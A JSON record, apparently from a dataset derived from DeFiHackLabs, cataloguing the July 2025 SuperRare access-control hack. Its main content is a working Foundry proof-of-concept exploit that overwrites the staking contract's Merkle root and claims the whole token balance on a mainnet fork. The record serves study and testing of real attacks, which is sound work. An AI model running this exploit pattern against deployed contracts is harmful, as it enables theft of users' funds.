@@ -1,0 +1,28 @@
+{
+  "id": "defihack_20250728_superrare",
+  "slug": "superrare_swc103accesscon",
+  "vuln_type": "SWC-103-Access-Control",
+  "protocol_name": "SuperRare",
+  "attack_date": "2025-07-28",
+  "tags": [
+    "DeFiHackLabs",
+    "defihacklabs",
+    "real-attack",
+    "solidity"
+  ],
+  "attack_primitives": [],
+  "aliases": [],
+  "description": "SuperRare - Access Control - Lost: 730K USD - Lost: 730K USD",
+  "poc_template": "// SPDX-License-Identifier: UNLICENSED\npragma solidity ^0.8.15;\n\nimport \"../basetest.sol\";\nimport \"../interface.sol\";\n\n// @KeyInfo - Total Lost : 730K USD\n// Attacker : https://etherscan.io/address/0x5b9b4b4dafbcfceea7afba56958fcbb37d82d4a2\n// Attack Contract : https://etherscan.io/address/0x08947cedf35f9669012bda6fda9d03c399b017ab\n// Vulnerable Contract : https://etherscan.io/address/0xfFB512B9176D527C5D32189c3e310Ed4aB2Bb9eC\n// Attack Tx : https://app.blocksec.com/explorer/tx/eth/0xd813751bfb98a51912b8394b5856ae4515be6a9c6e5583e06b41d9255ba6e3c1\n\n// @Info\n// Vulnerable Contract Code : https://etherscan.io/address/0xfFB512B9176D527C5D32189c3e310Ed4aB2Bb9eC#code\n\n// @Analysis\n// Post-mortem : N/A\n// Twitter Guy : https://x.com/SlowMist_Team/status/1949770231733530682\n// Hacking God : https://blog.solidityscan.com/superrare-hack-analysis-488d544d89e0\npragma solidity ^0.8.0;\n\naddress constant ERC1967Proxy = 0x3f4D749675B3e48bCCd932033808a7079328Eb48;\naddress constant RARE_TOKEN = 0xba5BDe662c17e2aDFF1075610382B9B691296350;\naddress constant ATTACKER = 0x5B9B4B4DaFbCfCEEa7aFbA56958fcBB37d82D4a2;\naddress constant ATTACK_CONTRACT = 0x08947cedf35f9669012bDA6FdA9d03c399B017Ab;\n\n// 1753690919\ncontract SuperRare is BaseTestWithBalanceLog {\n    uint256 blocknumToForkFrom = 23016423 - 1;\n\n    function setUp() public {\n        vm.createSelectFork(\"mainnet\", blocknumToForkFrom);\n        //Change this to the target token to get token balance of,Keep it address 0 if its ETH that is gotten at the end of the exploit\n        fundingToken = RARE_TOKEN;\n    }\n\n    function testExploit() public balanceLog {\n        // deploy attack contract and etch it to ATTACK_CONTRACT address\n        AttackContract acTemp = new AttackContract();\n        bytes memory code = address(acTemp).code;\n        vm.etch(ATTACK_CONTRACT, code);\n        AttackContract ac = AttackContract(ATTACK_CONTRACT);\n\n        uint256 stakingContractBalance = ac.getStakingContractBalance();\n        console.log(\"stakingContractBalance\", stakingContractBalance);\n        // 11907874713019104529057960\n    \n        uint256 tokenBalance = ac.getTokenBalance();\n        console.log(\"attackContract Balance Before\", tokenBalance);\n        // 0\n\n        bytes32 fakeRoot = 0x93f3c0d0d71a7c606fe87524887594a106b44c65d46fa72a42d80bd6259ade7e;\n        ac.attack(fakeRoot, stakingContractBalance);\n\n        uint256 tokenBalanceAfter = ac.getTokenBalance();\n        console.log(\"attackContract Balance After\", tokenBalanceAfter);\n        // 11907874713019104529057960\n    }\n}\n\ncontract AttackContract {\n    function getStakingContractBalance() public view returns (uint256) {\n        return IERC20(RARE_TOKEN).balanceOf(ERC1967Proxy);\n    }\n    function getTokenBalance() public view returns (uint256) {\n        return IERC20(RARE_TOKEN).balanceOf(address(this));\n    }\n    function attack(bytes32 newRoot, uint256 amout) public {\n        IERC1967Proxy target = IERC1967Proxy(ERC1967Proxy);\n        target.updateMerkleRoot(newRoot);\n        bytes32[] memory proof = new bytes32[](0);\n        target.claim(amout, proof);\n    }\n}\n\ninterface IERC1967Proxy {\n    function updateMerkleRoot(bytes32 newRoot) external;\n    function claim(uint256 amount, bytes32[] calldata proof) external;\n}\n",
+  "metadata": {
+    "attacker": "",
+    "attack_contract": "",
+    "victim_contract": "",
+    "attack_tx": "",
+    "references": [],
+    "sol_path": "src/test/2025-07/SuperRare_exp.sol",
+    "source_repo": "DeFiHackLabs",
+    "is_unlisted": false,
+    "lost_amount": "730K USD"
+  }
+}
